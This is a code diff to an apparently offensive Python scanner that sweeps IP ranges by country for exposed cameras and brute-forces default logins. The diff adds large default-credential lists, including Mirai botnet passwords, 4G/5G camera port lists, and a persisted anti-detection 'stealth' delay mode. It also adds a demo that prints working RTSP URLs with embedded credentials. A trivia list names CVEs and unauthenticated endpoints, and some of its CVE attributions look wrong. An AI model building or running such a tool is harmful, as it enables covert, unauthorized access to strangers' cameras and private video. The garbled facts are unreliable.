@@ -29,6 +29,10 @@ import math
 # Get script directory for relative file paths
 SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
 
+# Parsed CLI arguments — populated by main() after argparse runs.
+# Other modules read this via getattr(_CLI_ARGS, 'flag_name', default).
+_CLI_ARGS = None
+
 RIR_URLS = {
     'apnic': 'https://ftp.apnic.net/stats/apnic/delegated-apnic-latest',
     'ripe': 'https://ftp.ripe.net/ripe/stats/delegated-ripencc-latest',
@@ -430,7 +434,7 @@ COUNTRIES = {
     '44': {'name': 'Singapore', 'code': 'SG', 'file': 'SG_IP.txt', 'rir': 'apnic'},
     '45': {'name': 'Thailand', 'code': 'TH', 'file': 'TH_IP.txt', 'rir': 'apnic'},
     '46': {'name': 'Tokelau', 'code': 'TK', 'file': 'TK_IP.txt', 'rir': 'apnic'},
-    '47': {'name': 'Timor-Leste', 'code': 'TL', 'file': 'TL_IP.txt', 'rir': 'apnic'},
+    '47': {'name': 'Timor-Leste (East Timor)', 'code': 'TL', 'file': 'TL_IP.txt', 'rir': 'apnic'},
     '48': {'name': 'Tonga', 'code': 'TO', 'file': 'TO_IP.txt', 'rir': 'apnic'},
     '49': {'name': 'Tuvalu', 'code': 'TV', 'file': 'TV_IP.txt', 'rir': 'apnic'},
     '50': {'name': 'Taiwan', 'code': 'TW', 'file': 'TW_IP.txt', 'rir': 'apnic'},
@@ -439,20 +443,20 @@ COUNTRIES = {
     '53': {'name': 'Wallis and Futuna', 'code': 'WF', 'file': 'WF_IP.txt', 'rir': 'apnic'},
     '54': {'name': 'Samoa', 'code': 'WS', 'file': 'WS_IP.txt', 'rir': 'apnic'},
     '55': {'name': 'Andorra', 'code': 'AD', 'file': 'AD_IP.txt', 'rir': 'ripe'},
-    '56': {'name': 'UAE', 'code': 'AE', 'file': 'AE_IP.txt', 'rir': 'ripe'},
+    '56': {'name': 'United Arab Emirates', 'code': 'AE', 'file': 'AE_IP.txt', 'rir': 'ripe'},
     '57': {'name': 'Albania', 'code': 'AL', 'file': 'AL_IP.txt', 'rir': 'ripe'},
     '58': {'name': 'Armenia', 'code': 'AM', 'file': 'AM_IP.txt', 'rir': 'ripe'},
     '59': {'name': 'Austria', 'code': 'AT', 'file': 'AT_IP.txt', 'rir': 'ripe'},
     '60': {'name': 'Aland Islands', 'code': 'AX', 'file': 'AX_IP.txt', 'rir': 'ripe'},
     '61': {'name': 'Azerbaijan', 'code': 'AZ', 'file': 'AZ_IP.txt', 'rir': 'ripe'},
-    '62': {'name': 'Bosnia', 'code': 'BA', 'file': 'BA_IP.txt', 'rir': 'ripe'},
+    '62': {'name': 'Bosnia and Herzegovina', 'code': 'BA', 'file': 'BA_IP.txt', 'rir': 'ripe'},
     '63': {'name': 'Belgium', 'code': 'BE', 'file': 'BE_IP.txt', 'rir': 'ripe'},
     '64': {'name': 'Bulgaria', 'code': 'BG', 'file': 'BG_IP.txt', 'rir': 'ripe'},
     '65': {'name': 'Bahrain', 'code': 'BH', 'file': 'BH_IP.txt', 'rir': 'ripe'},
     '66': {'name': 'Belarus', 'code': 'BY', 'file': 'BY_IP.txt', 'rir': 'ripe'},
     '67': {'name': 'Switzerland', 'code': 'CH', 'file': 'CH_IP.txt', 'rir': 'ripe'},
     '68': {'name': 'Cyprus', 'code': 'CY', 'file': 'CY_IP.txt', 'rir': 'ripe'},
-    '69': {'name': 'Czech Republic', 'code': 'CZ', 'file': 'CZ_IP.txt', 'rir': 'ripe'},
+    '69': {'name': 'Czechia', 'code': 'CZ', 'file': 'CZ_IP.txt', 'rir': 'ripe'},
     '70': {'name': 'Germany', 'code': 'DE', 'file': 'DE_IP.txt', 'rir': 'ripe'},
     '71': {'name': 'Denmark', 'code': 'DK', 'file': 'DK_IP.txt', 'rir': 'ripe'},
     '72': {'name': 'Estonia', 'code': 'EE', 'file': 'EE_IP.txt', 'rir': 'ripe'},
@@ -489,6 +493,7 @@ COUNTRIES = {
     '103': {'name': 'Moldova', 'code': 'MD', 'file': 'MD_IP.txt', 'rir': 'ripe'},
     '104': {'name': 'Montenegro', 'code': 'ME', 'file': 'ME_IP.txt', 'rir': 'ripe'},
     '105': {'name': 'North Macedonia', 'code': 'MK', 'file': 'MK_IP.txt', 'rir': 'ripe'},
+    # (Republic of North Macedonia — official name since 2019)
     '106': {'name': 'Malta', 'code': 'MT', 'file': 'MT_IP.txt', 'rir': 'ripe'},
     '107': {'name': 'Netherlands', 'code': 'NL', 'file': 'NL_IP.txt', 'rir': 'ripe'},
     '108': {'name': 'Norway', 'code': 'NO', 'file': 'NO_IP.txt', 'rir': 'ripe'},
@@ -525,7 +530,7 @@ COUNTRIES = {
     '139': {'name': 'Grenada', 'code': 'GD', 'file': 'GD_IP.txt', 'rir': 'arin'},
     '140': {'name': 'Guadeloupe', 'code': 'GP', 'file': 'GP_IP.txt', 'rir': 'arin'},
     '141': {'name': 'Jamaica', 'code': 'JM', 'file': 'JM_IP.txt', 'rir': 'arin'},
-    '142': {'name': 'Saint Kitts', 'code': 'KN', 'file': 'KN_IP.txt', 'rir': 'arin'},
+    '142': {'name': 'Saint Kitts and Nevis', 'code': 'KN', 'file': 'KN_IP.txt', 'rir': 'arin'},
     '143': {'name': 'Cayman Islands', 'code': 'KY', 'file': 'KY_IP.txt', 'rir': 'arin'},
     '144': {'name': 'Saint Lucia', 'code': 'LC', 'file': 'LC_IP.txt', 'rir': 'arin'},
     '145': {'name': 'Martinique', 'code': 'MQ', 'file': 'MQ_IP.txt', 'rir': 'arin'},
@@ -535,7 +540,7 @@ COUNTRIES = {
     '149': {'name': 'Turks and Caicos', 'code': 'TC', 'file': 'TC_IP.txt', 'rir': 'arin'},
     '150': {'name': 'Trinidad and Tobago', 'code': 'TT', 'file': 'TT_IP.txt', 'rir': 'arin'},
     '151': {'name': 'United States', 'code': 'US', 'file': 'US_IP.txt', 'rir': 'arin'},
-    '152': {'name': 'Saint Vincent', 'code': 'VC', 'file': 'VC_IP.txt', 'rir': 'arin'},
+    '152': {'name': 'Saint Vincent and the Grenadines', 'code': 'VC', 'file': 'VC_IP.txt', 'rir': 'arin'},
     '153': {'name': 'British Virgin Islands', 'code': 'VG', 'file': 'VG_IP.txt', 'rir': 'arin'},
     '154': {'name': 'US Virgin Islands', 'code': 'VI', 'file': 'VI_IP.txt', 'rir': 'arin'},
     '155': {'name': 'Argentina', 'code': 'AR', 'file': 'AR_IP.txt', 'rir': 'lacnic'},
@@ -568,12 +573,12 @@ COUNTRIES = {
     '182': {'name': 'Burundi', 'code': 'BI', 'file': 'BI_IP.txt', 'rir': 'afrinic'},
     '183': {'name': 'Benin', 'code': 'BJ', 'file': 'BJ_IP.txt', 'rir': 'afrinic'},
     '184': {'name': 'Botswana', 'code': 'BW', 'file': 'BW_IP.txt', 'rir': 'afrinic'},
-    '185': {'name': 'DR Congo', 'code': 'CD', 'file': 'CD_IP.txt', 'rir': 'afrinic'},
+    '185': {'name': 'DR Congo (DRC)', 'code': 'CD', 'file': 'CD_IP.txt', 'rir': 'afrinic'},
     '186': {'name': 'Central African Republic', 'code': 'CF', 'file': 'CF_IP.txt', 'rir': 'afrinic'},
     '187': {'name': 'Congo', 'code': 'CG', 'file': 'CG_IP.txt', 'rir': 'afrinic'},
-    '188': {'name': 'Ivory Coast', 'code': 'CI', 'file': 'CI_IP.txt', 'rir': 'afrinic'},
+    '188': {'name': "Côte d'Ivoire", 'code': 'CI', 'file': 'CI_IP.txt', 'rir': 'afrinic'},
     '189': {'name': 'Cameroon', 'code': 'CM', 'file': 'CM_IP.txt', 'rir': 'afrinic'},
-    '190': {'name': 'Cape Verde', 'code': 'CV', 'file': 'CV_IP.txt', 'rir': 'afrinic'},
+    '190': {'name': 'Cabo Verde', 'code': 'CV', 'file': 'CV_IP.txt', 'rir': 'afrinic'},
     '191': {'name': 'Djibouti', 'code': 'DJ', 'file': 'DJ_IP.txt', 'rir': 'afrinic'},
     '192': {'name': 'Algeria', 'code': 'DZ', 'file': 'DZ_IP.txt', 'rir': 'afrinic'},
     '193': {'name': 'Eritrea', 'code': 'ER', 'file': 'ER_IP.txt', 'rir': 'afrinic'},
@@ -607,8 +612,8 @@ COUNTRIES = {
     '221': {'name': 'Senegal', 'code': 'SN', 'file': 'SN_IP.txt', 'rir': 'afrinic'},
     '222': {'name': 'Somalia', 'code': 'SO', 'file': 'SO_IP.txt', 'rir': 'afrinic'},
     '223': {'name': 'South Sudan', 'code': 'SS', 'file': 'SS_IP.txt', 'rir': 'afrinic'},
-    '224': {'name': 'Sao Tome', 'code': 'ST', 'file': 'ST_IP.txt', 'rir': 'afrinic'},
-    '225': {'name': 'Eswatini', 'code': 'SZ', 'file': 'SZ_IP.txt', 'rir': 'afrinic'},
+    '224': {'name': 'São Tomé and Príncipe', 'code': 'ST', 'file': 'ST_IP.txt', 'rir': 'afrinic'},
+    '225': {'name': 'Eswatini (Swaziland)', 'code': 'SZ', 'file': 'SZ_IP.txt', 'rir': 'afrinic'},
     '226': {'name': 'Chad', 'code': 'TD', 'file': 'TD_IP.txt', 'rir': 'afrinic'},
     '227': {'name': 'Togo', 'code': 'TG', 'file': 'TG_IP.txt', 'rir': 'afrinic'},
     '228': {'name': 'Tunisia', 'code': 'TN', 'file': 'TN_IP.txt', 'rir': 'afrinic'},
@@ -789,10 +794,130 @@ MODEL_DEFAULT_CREDS: dict = {
     'hanwha':    [('admin','admin4321'),('admin','admin'),('admin','4321')],
     'amcrest':   [('admin','admin'),('admin','admin123'),('admin','')],
     'uniview':   [('admin','123456'),('admin','Admin123'),('admin','')],
-    'reolink':   [('admin',''),('admin','123456')],
     'tp-link':   [('admin','admin'),('admin',''),('admin','tplink')],
     'wyze':      [('admin','admin'),('admin','wyze')],
+    # ── 4G/5G modem-attached cameras ──────────────────────────────────────
+    'huawei':    [('admin','Admin@huawei'),('admin','Huawei@123'),('admin','huawei'),
+                  ('admin','admin'),('admin','12345'),('admin','')],
+    'zte':       [('admin','zte'),('admin','ZTE@123'),('admin','ZTE123'),
+                  ('admin','admin'),('admin','12345'),('admin','1234')],
+    'xm':        [('admin','xc3511'),('admin','jvbss'),('xmhdipc','jvbss'),
+                  ('admin','admin'),('admin','12345')],
+    'xiongmai':  [('admin','xc3511'),('admin','jvbss'),('xmhdipc','jvbss'),
+                  ('admin','admin'),('admin','12345')],
+    'ipcam':     [('ipcam','ipcam'),('admin','ipcam'),('admin',''),('admin','admin')],
+    'generic':   [('admin','admin'),('admin','12345'),('admin',''),('root','root'),
+                  ('admin','1234'),('admin','123456')],
 }
+
+# ── 4G/5G modem-camera specific credentials (used in 4G/5G scan mode) ────────
+# These are common factory-default passwords for cameras/devices on mobile ISP ranges.
+# Includes: Huawei OEM, ZTE, XiongMai/XM chipset, Hisilicon, ipcam brands.
+_4G_MODEM_CREDS: list = [
+    # XiongMai / XM chipset (most budget Chinese 4G cams)
+    ("admin",    "xc3511"),
+    ("admin",    "jvbss"),
+    ("xmhdipc",  "jvbss"),
+    ("xmhdipc",  "xmhdipc"),
+    ("root",     "vizxv"),
+    ("admin",    "vizxv"),
+    ("admin",    "xm123456"),
+    # Huawei OEM cameras / routers
+    ("admin",    "Admin@huawei"),
+    ("admin",    "Huawei@123"),
+    ("admin",    "huawei"),
+    ("admin",    "Admin@1234"),
+    # ZTE modems / cameras
+    ("admin",    "zte"),
+    ("admin",    "ZTE@123"),
+    ("admin",    "ZTE123"),
+    ("admin",    "zte1234"),
+    # Hisilicon-based cameras
+    ("admin",    "hi3518"),
+    ("admin",    "hisilicon"),
+    ("root",     "hi3518"),
+    # Generic ipcam brands
+    ("ipcam",    "ipcam"),
+    ("ipc",      "ipc"),
+    ("camera",   "camera"),
+    ("admin",    "ipcam"),
+    ("admin",    "ipcam123"),
+    # Cheap 4G-attached DVR/NVR
+    ("admin",    "dvr"),
+    ("admin",    "dvr1234"),
+    ("admin",    "nvr"),
+    ("admin",    "nvr1234"),
+    ("888888",   "888888"),
+    ("666666",   "666666"),
+    # Common mobile/wifi router admin panels
+    ("admin",    "wifi"),
+    ("admin",    "wireless"),
+    ("admin",    "mobile"),
+    ("admin",    "internet"),
+    # Simple numerics very common on budget cams
+    ("admin",    ""),
+    ("admin",    "admin"),
+    ("admin",    "12345"),
+    ("admin",    "123456"),
+    ("admin",    "1234"),
+    ("admin",    "0000"),
+    ("admin",    "111111"),
+    ("admin",    "888888"),
+    ("root",     ""),
+    ("root",     "root"),
+    ("root",     "admin"),
+    ("root",     "12345"),
+    ("root",     "pass"),
+    # TP-Link / generic wireless routers with cam
+    ("admin",    "tplink1234"),
+    ("admin",    "tp@admin"),
+    ("admin",    "Tp@1234"),
+    # Huawei extended
+    ("admin",    "admin@huawei"),
+    ("admin",    "12345678"),
+    ("admin",    "Huawei1234"),
+    # Generic user/guest/service accounts
+    ("user",     "user"),
+    ("user",     "12345"),
+    ("guest",    "guest"),
+    ("guest",    ""),
+    ("service",  "service"),
+    ("operator", "operator"),
+    # More numeric variants
+    ("admin",    "000000"),
+    ("admin",    "9999"),
+    ("admin",    "admin1234"),
+    ("admin",    "abcd1234"),
+    ("admin",    "1qaz2wsx"),
+    ("admin",    "p@ssw0rd"),
+    ("admin",    "pass123"),
+    # Yi / Xiaomi cameras
+    ("admin",    "yi1234"),
+    ("admin",    "xiaomi"),
+    ("admin",    "mi12345"),
+    # Reolink / Annke
+    ("admin",    "reolink"),
+    ("admin",    "annke"),
+    # Mirai botnet defaults (common on compromised cams — good indicator)
+    ("root",     "xc3511"),
+    ("root",     "vizxv"),
+    ("root",     "7ujMko0admin"),
+    ("root",     "7ujMko0vizxv"),
+    ("admin",    "7ujMko0admin"),
+    # DVR/NVR legacy defaults
+    ("admin",    "admin@123"),
+    ("666666",   "666666"),
+    ("999999",   "999999"),
+    ("123456",   "123456"),
+]
+
+def _merge_4g_creds(base_creds: list) -> list:
+    """Merge standard credentials with 4G/5G modem-camera specific defaults.
+    Deduplicates while keeping 4G-specific creds near the front."""
+    seen = set(base_creds)
+    extra = [c for c in _4G_MODEM_CREDS if c not in seen]
+    # Put the most common 4G defaults first, then the rest
+    return extra + base_creds
 
 # ── Lockout cooldown timestamp (for indicator in live progress bar) ────────────
 _lockout_cooldown_ts: float = 0.0
@@ -801,6 +926,30 @@ _lockout_cd_lock = threading.Lock()
 # ── Quick-scan mode (--quick: only 4 most common ports) ───────────────────────
 _quick_scan_mode: bool = False
 _QUICK_PORTS = [80, 554, 8080, 37777]
+
+# ── Ports specific to 4G/5G modem-attached cameras ─────────────────────────────
+# Extends the default scan list with ports commonly found on mobile-carrier IPs:
+# cheap Chinese/XiongMai cameras, DVR/NVR boxes, Huawei/ZTE routers with cam,
+# ONVIF-capable devices, and P2P cloud cameras.
+_4G_PORTS: list = [
+    80, 81, 82, 83,           # HTTP and alternates
+    443, 8443,                 # HTTPS
+    8000, 8080, 8081, 8082, 8083, 8084, 8085, 8090, 8091,  # HTTP alt
+    8200, 8888, 9000, 9001,    # Common cam HTTP variants
+    37777, 37778, 37779,       # Dahua SDK
+    34567, 4567,               # Generic DVR
+    4000, 4321,                # DVR/NVR mgmt
+    2000, 2001,                # DVR serial / mgmt
+    7080,                      # ONVIF
+    8899,                      # XiongMai / budget IP cams
+    9999,                      # Foscam / generic
+    18080, 18081,              # Hikvision / DVR variants
+    6789,                      # Huawei / ZTE
+    50000, 50001,              # P2P cloud cameras
+    1024, 1025, 1050, 3000,    # Misc cam ports
+    554, 8554, 10554,          # RTSP (port-open detection only)
+    52869,                     # UPNP (common on modem-attached cams)
+]
 
 # ── Counter-only lock (scanned_count increments — separate from results_lock) ──
 _counter_lock = threading.Lock()
@@ -1219,9 +1368,45 @@ def get_next_proxy() -> dict:
     return p
 
 # ── Anti-Detection / Stealth Mode ────────────────────────────────────────────
-_stealth_mode = False
-_STEALTH_MIN  = 0.05
-_STEALTH_MAX  = 0.35
+_stealth_mode        = False
+_STEALTH_MIN         = 0.20   # default: Medium preset
+_STEALTH_MAX         = 0.60   # default: Medium preset
+_STEALTH_PRESET_NAME = 'Medium'
+
+_STEALTH_CONFIG_FILE = os.path.join(
+    os.path.dirname(os.path.abspath(__file__)), 'stealth_config.json'
+)
+
+def save_stealth_config() -> None:
+    """Persist current stealth settings to stealth_config.json next to the script."""
+    import json as _json
+    try:
+        with open(_STEALTH_CONFIG_FILE, 'w') as _f:
+            _json.dump({
+                'enabled': _stealth_mode,
+                'min':     _STEALTH_MIN,
+                'max':     _STEALTH_MAX,
+                'preset':  _STEALTH_PRESET_NAME,
+            }, _f, indent=2)
+    except Exception:
+        pass  # non-fatal — settings just won't persist
+
+def load_stealth_config() -> None:
+    """Load stealth settings saved by a previous session, if the file exists."""
+    global _stealth_mode, _STEALTH_MIN, _STEALTH_MAX, _STEALTH_PRESET_NAME
+    import json as _json
+    if not os.path.isfile(_STEALTH_CONFIG_FILE):
+        return
+    try:
+        with open(_STEALTH_CONFIG_FILE) as _f:
+            cfg = _json.load(_f)
+        _stealth_mode        = bool(cfg.get('enabled', False))
+        _STEALTH_MIN         = float(cfg.get('min', 0.20))
+        _STEALTH_MAX         = float(cfg.get('max', 0.60))
+        _STEALTH_PRESET_NAME = str(cfg.get('preset', 'Medium'))
+    except Exception:
+        pass  # corrupt file — keep defaults
+
 def stealth_delay() -> None:
     if _stealth_mode:
         import random as _rnd
@@ -1234,7 +1419,10 @@ _MASCOT_ART = {
     'empty':    ("   (._.)  \n    /|\\\n    / \\",   '\033[93m'),
     'error':    ("   (x_x)\n    /|\\\n    / \\",     '\033[91m'),
     'scanning': ("   (0_0)~~\n   /|   \n   / \\",   '\033[96m'),
+    'auth':     ("   (o_-)--\n   /|   \n   / \\",   '\033[93m'),
+    'saved':    ("   (^_^)/\n   /|   \n   / \\",    '\033[92m'),
 }
+
 def mascot_react(event: str = 'idle', message: str = '') -> None:
     """Print the ASCII mascot reacting to a scan event."""
     frame, color = _MASCOT_ART.get(event, _MASCOT_ART['idle'])
@@ -1242,6 +1430,98 @@ def mascot_react(event: str = 'idle', message: str = '') -> None:
     print(f"\n{color}{frame}{rst}")
     if message:
         print(f"{color}  ► {message}{rst}\n")
+
+def run_mascot_demo() -> None:
+    """Full animated scan preview — simulates a real scan sequence with live output."""
+    import random as _r
+    G, R, Y, C, W, M = '\033[92m', '\033[91m', '\033[93m', '\033[96m', '\033[0m', '\033[95m'
+    B = '\033[94m'
+
+    # Fake scan data
+    _fake_ips = [
+        f"{_r.randint(1,223)}.{_r.randint(0,255)}.{_r.randint(0,255)}.{_r.randint(1,254)}"
+        for _ in range(18)
+    ]
+    _found_idx  = [2, 7, 13]   # indexes that will be "found"
+    _creds_list = [('admin','admin'), ('admin','12345'), ('admin',''), ('root','root')]
+    _ports      = [554, 8554, 8000, 80]
+
+    print(f"\n{C}{'═'*64}{W}")
+    print(f"{C}  📡  Scan Mascot Demo — Simulated Live Scan Preview{W}")
+    print(f"{C}{'═'*64}{W}\n")
+    time.sleep(0.4)
+
+    # Phase 1 – startup
+    mascot_react('idle', "Initialising scanner…")
+    time.sleep(0.5)
+
+    print(f"  {C}[*] Loading IP range   {W}▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓  {len(_fake_ips)} targets")
+    time.sleep(0.3)
+    print(f"  {C}[*] Credential list    {W}▓▓▓▓▓▓▓▓  {len(_creds_list)} pairs")
+    time.sleep(0.3)
+    print(f"  {C}[*] Threads            {W}▓▓▓▓  50 workers\n")
+    time.sleep(0.5)
+
+    # Phase 2 – scanning loop
+    mascot_react('scanning', "Port scanning in progress…")
+    _found_cameras = []
+    for i, ip in enumerate(_fake_ips):
+        port = _r.choice(_ports)
+        if i in _found_idx:
+            print(f"  {G}[+] {ip}:{port:<5}{W}  OPEN   ← camera detected")
+            _found_cameras.append((ip, port))
+            time.sleep(0.18)
+        else:
+            print(f"  {R}[-] {ip}:{port:<5}{W}  closed")
+            time.sleep(0.07)
+
+    print(f"\n  {G}[✓] Port scan done — {len(_found_cameras)} camera(s) found out of {len(_fake_ips)}{W}\n")
+    time.sleep(0.5)
+
+    # Phase 3 – credential brute-force
+    if _found_cameras:
+        mascot_react('auth', "Testing default credentials…")
+        _valid = []
+        for ip, port in _found_cameras:
+            for user, pwd in _creds_list:
+                display_pwd = pwd if pwd else '(blank)'
+                print(f"  {Y}[~] {ip}:{port}  {W}trying {user}:{display_pwd} …", end=' ', flush=True)
+                time.sleep(0.22)
+                if (user, pwd) == ('admin', 'admin'):
+                    print(f"{G}✓ LOGIN OK{W}")
+                    _valid.append((ip, port, user, pwd))
+                    break
+                else:
+                    print(f"{R}✗{W}")
+            time.sleep(0.1)
+
+        print()
+        if _valid:
+            # Phase 4 – found
+            mascot_react('found', f"{len(_valid)} camera(s) with valid credentials!")
+            for ip, port, u, p in _valid:
+                rtsp = f"rtsp://{u}:{p}@{ip}:{port}/cam/realmonitor?channel=1&subtype=0"
+                print(f"  {G}[★] VALID  {W}{ip}:{port}  user={u}  pass={p if p else '(blank)'}")
+                print(f"      {B}RTSP   {W}{rtsp}")
+            print()
+            time.sleep(0.4)
+
+            # Phase 5 – saved
+            mascot_react('saved', "Results saved to ValidCamera_XX_demo.txt")
+            print(f"  {G}[✓] TXT export  {W}ValidCamera_XX_demo.txt")
+            print(f"  {G}[✓] M3U export  {W}ValidCamera_XX_demo.m3u")
+            time.sleep(0.3)
+        else:
+            mascot_react('empty', "No valid credentials found.")
+    else:
+        mascot_react('empty', "No cameras responded on any port.")
+
+    # Phase 6 – stats bar
+    print(f"\n{C}{'─'*64}{W}")
+    print(f"  {W}Scanned : {len(_fake_ips):>4}   "
+          f"{G}Found : {len(_found_cameras):>2}   "
+          f"{'Valid':>5} : {len(_valid) if _found_cameras else 0:>2}{W}")
+    print(f"{C}{'─'*64}{W}\n")
 
 def load_geo_api_keys_from_config() -> None:
     """Load geo API key list from telegram_config.json if present."""
@@ -1398,46 +1678,105 @@ def _start_mem_monitor() -> None:
 
 # ── Random Cyber Facts ────────────────────────────────────────────────────────
 _CYBER_FACTS = [
+    # ── Credentials & Authentication ──────────────────────────────────────────
     "Over 80% of IP cameras ship with default credentials that are never changed.",
+    "HTTP Digest Auth was introduced in 1997 (RFC 2069) and is still widely used in cameras.",
+    "'admin/admin' is the single most common credential pair found on internet-facing cameras.",
+    "Blank passwords account for ~12% of valid logins on exposed Dahua devices.",
+    "Many cameras store credentials in plaintext inside /mnt/mtd/Config/Account1.",
+    "Hikvision SADP tool broadcasts UDP to find devices — but also exposes the LAN subnet.",
+    "Some Dahua models accept any password for the 'default' username during setup mode.",
+    "HTTP Basic Auth sends credentials base64-encoded — trivially reversible, not encrypted.",
+    "ONVIF allows anonymous media access if the camera's auth profile is set to 'None'.",
+    # ── CVEs & Exploits ────────────────────────────────────────────────────────
+    "CVE-2021-36260 Hikvision command injection had a CVSS score of 9.8 (Critical).",
+    "The CVE-2021-33044 Dahua auth bypass affects 1.7M+ devices worldwide.",
+    "CVE-2017-7921 let attackers bypass Hikvision auth entirely via a crafted URL.",
+    "CVE-2022-28171 allows pre-auth RCE on Reolink cameras via the RTSP service.",
+    "CVE-2018-10660 gave root shell on many Hikvision cameras via a hidden backdoor account.",
+    "Axis cameras had CVE-2018-10661 — a path-traversal allowing config file read.",
     "The Mirai botnet in 2016 compromised 600,000+ IoT devices — mostly cameras.",
+    "Mirai's source code was published on Hackforums in 2016, spawning dozens of variants.",
+    "The Kaiji botnet targets SSH and Telnet on cameras, not just the web interface.",
+    # ── Protocols & Ports ─────────────────────────────────────────────────────
     "RTSP (port 554) was designed in 1998 and has no built-in encryption.",
+    "Port 37777 is Dahua's proprietary management protocol — often left open by default.",
+    "Port 34567 is used by XMEye/XiongMai firmware — found on millions of OEM cameras.",
+    "SIP (port 5060) is often open on cameras that support two-way audio intercom.",
+    "ONVIF WS-Discovery uses UDP multicast on 239.255.255.250:3702.",
+    "Port 8000 is the default Hikvision SDK port — separate from the web interface.",
+    "Port 8081-8085 are commonly used by alternative camera web interfaces.",
+    "Telnet (port 23) is still enabled by default on many budget camera firmwares.",
+    "Port 9527 is used by the TP-Link Tapo cloud relay service for camera access.",
+    "RTMPS (port 443) is increasingly used by cloud cameras to bypass firewall blocks.",
+    # ── Market & Scale ────────────────────────────────────────────────────────
     "Shodan indexes over 1 million publicly accessible cameras worldwide.",
     "Hikvision holds ~40% of the global video surveillance market share.",
-    "The average IoT device is attacked within 5 minutes of connecting to the internet.",
-    "HTTP Digest Auth was introduced in 1997 (RFC 2069) and is still widely used.",
-    "Port 37777 is Dahua's proprietary management protocol — often left open.",
-    "ONVIF was founded by Axis, Bosch, and Sony in 2008.",
-    "A JA3 fingerprint identifies TLS clients by their ClientHello parameters.",
-    "The average time to detect a network intrusion in 2023 was 204 days.",
-    "IPv4 has ~4.3 billion addresses; only ~300 million route to public cameras.",
-    "P2P camera UIDs follow BRAND-XXXXXX-XXXXXX for cloud relay access.",
+    "Dahua and Hikvision together account for over 55% of all IP cameras shipped globally.",
+    "IPv4 has ~4.3 billion addresses; roughly 300 million route to publicly reachable cameras.",
+    "CGNAT (Carrier-Grade NAT) puts thousands of 4G cameras behind a single public IP.",
+    "There are an estimated 770 million surveillance cameras installed worldwide as of 2024.",
+    "The global IP camera market is projected to exceed $25 billion by 2028.",
+    "~15% of internet-facing cameras respond to unauthenticated RTSP DESCRIBE requests.",
+    "In 2023, over 400,000 cameras were indexed by Censys with open RTSP ports.",
+    # ── Firmware & Software ────────────────────────────────────────────────────
+    "Most embedded Linux cameras run BusyBox 1.x — a toolset released 15+ years ago.",
+    "Most camera firmware is updated less than once every 3 years on average.",
+    "Many cameras ship with OpenSSL 1.0.1 — EOL since 2019 — still unpatched.",
+    "XiongMai (Hangzhou Xiongmai) OEM hardware powers cameras sold under 100+ brand names.",
+    "Dahua's DHAV video container format is proprietary — requires special tools to decode.",
+    "Ambarella SoC chips power cameras from GoPro, Dahua, and Hikvision simultaneously.",
+    "Many cameras expose a UART debug console on exposed PCB pads — root access in seconds.",
+    "Firmware extracted via UART often reveals hardcoded RSA private keys for HTTPS.",
+    # ── Streaming & Video ─────────────────────────────────────────────────────
     "RTSP sub-streams (channel 102, 402) provide lower resolution for bandwidth savings.",
     "The NVR zero-channel (ch=0) stream is a composite of all connected cameras.",
-    "Most embedded Linux cameras run BusyBox 1.x — released 15+ years ago.",
-    "~15% of internet-facing cameras respond to unauthenticated RTSP DESCRIBE.",
-    "ONVIF Profile S covers streaming; Profile G adds recording; Profile T adds H.265.",
-    "SIP (port 5060) is often open on cameras that support two-way audio.",
-    "Dahua CGI: /cgi-bin/magicBox.cgi?action=getSystemInfo reveals info unauthenticated.",
-    "Hikvision ISAPI was first publicly documented in 2013 via a firmware leak.",
-    "CVE-2021-36260 Hikvision command injection had a CVSS score of 9.8 (Critical).",
-    "ARP poisoning can intercept camera streams on a LAN without credentials.",
-    "ONVIF WS-Discovery uses UDP multicast on 239.255.255.250:3702.",
     "FFMPEG can re-stream any RTSP feed: ffmpeg -i rtsp://... -c copy out.mp4",
-    "Port 8081-8085 are commonly used by alternative camera web interfaces.",
-    "The CVE-2021-33044 Dahua auth bypass affects 1.7M+ devices worldwide.",
-    "Axis cameras expose /axis-cgi/param.cgi for unauthenticated parameter reads.",
-    "Most camera firmware is updated less than once every 3 years on average.",
-    "CGNAT (Carrier-Grade NAT) puts thousands of 4G cameras behind a single IP.",
+    "H.265/HEVC saves ~50% bandwidth vs H.264 at the same quality — now standard on NVRs.",
+    "ONVIF Profile S covers streaming; Profile G adds recording; Profile T adds H.265.",
+    "RTSP over HTTP (port 80) tunnels camera streams through firewalls that block 554.",
+    "Smart 265 (Hikvision) and Smart H.265+ (Dahua) use AI ROI to reduce bitrate by 50-70%.",
+    "P2P camera UIDs follow BRAND-XXXXXX-XXXXXX for cloud relay access without port-forward.",
+    # ── Network & Recon ───────────────────────────────────────────────────────
+    "ARP poisoning can intercept unencrypted camera streams on a LAN without credentials.",
+    "ONVIF was founded by Axis, Bosch, and Sony in 2008 to standardise IP camera protocols.",
+    "A JA3 fingerprint identifies TLS clients by their ClientHello parameters.",
+    "The average time to detect a network intrusion in 2023 was 204 days (IBM Cost of Breach).",
+    "The average IoT device is attacked within 5 minutes of connecting to the internet.",
+    "Masscan can scan the entire IPv4 space in under 6 minutes at 10 Mpps.",
+    "ZMap scans the full IPv4 address space in 45 minutes on a gigabit link.",
+    "BGP hijacking has been used to redirect camera traffic through rogue AS nodes.",
+    "CGNAT RFC 6598 reserves 100.64.0.0/10 — packets from that range are NOT internet-routable.",
+    # ── CGI & Web Interfaces ──────────────────────────────────────────────────
+    "Dahua CGI: /cgi-bin/magicBox.cgi?action=getSystemInfo reveals firmware info unauthenticated.",
+    "Hikvision ISAPI was first publicly documented in 2013 via a firmware leak.",
+    "Axis cameras expose /axis-cgi/param.cgi for unauthenticated parameter reads on old firmware.",
+    "/ISAPI/Security/users endpoint on Hikvision returns username list without authentication.",
+    "Some cameras expose /dev/shm contents via directory traversal in the web CGI.",
+    "Snapshot CGI endpoints (/cgi-bin/snapshot.cgi) sometimes bypass auth on embedded cameras.",
+    # ── Misc Security ─────────────────────────────────────────────────────────
+    "SSRF via camera web UIs has been used to pivot into internal networks.",
+    "Many cameras disable TLS certificate verification for their cloud relay connections.",
+    "UPnP auto port-forwarding means cameras can expose themselves without the owner knowing.",
+    "MAC address OUI lookups can identify the camera manufacturer before any connection attempt.",
+    "WannaCry propagated over SMB — cameras running Windows CE were hit in hospitals.",
+    "The NSA's PLAYSET project included implants targeting security camera firmware.",
+    "Botnets built from cameras have launched DDoS attacks exceeding 1.35 Tbps.",
+    "GDPR fines for unprotected camera feeds in public spaces have exceeded €10M in Europe.",
 ]
 
 def random_cyber_fact() -> str:
     return _rnd.choice(_CYBER_FACTS)
 
